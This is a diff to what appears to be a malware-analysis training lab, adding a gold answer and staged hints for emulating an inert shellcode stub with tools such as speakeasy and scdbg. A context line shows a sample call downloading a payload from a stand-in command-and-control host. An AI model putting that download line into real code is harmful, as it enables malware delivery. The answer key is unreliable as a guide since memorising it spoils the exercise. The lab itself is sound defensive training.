@@ -600,6 +600,16 @@ InternetOpenUrlA(hInternet, "http://malicious.c2/payload", NULL, 0, 0, 0);
 
 ---
 
+
+**Self-check (gold answer)**
+- Disassembling/emulating `exercise/shellcode.bin` reveals a NOP sled (`0x90`), int3 traps (`0xCC`),
+- and planted strings `calc.exe` + `LAB_BENIGN_MARKER_v1` -- it performs NO WinExec call (inert stub).
+
+**Hints (staged -- reveal one at a time)**
+1. _Nudge:_ It is an inert stub: emulation halts on the int3 traps and there is no real API call to hook.
+2. _Technique:_ [Speakeasy shellcode emulation](https://github.com/mandiant/speakeasy)
+3. _Solution:_ `strings exercise/shellcode.bin` to see the planted strings; `speakeasy -t exercise/shellcode.bin -r -a x86` or `scdbg -f exercise/shellcode.bin`.
+
 ## MITRE ATT&CK & DFIR phase
 Emulation-based analysis maps to the following **MITRE ATT&CK techniques** and **DFIR phases**:
 
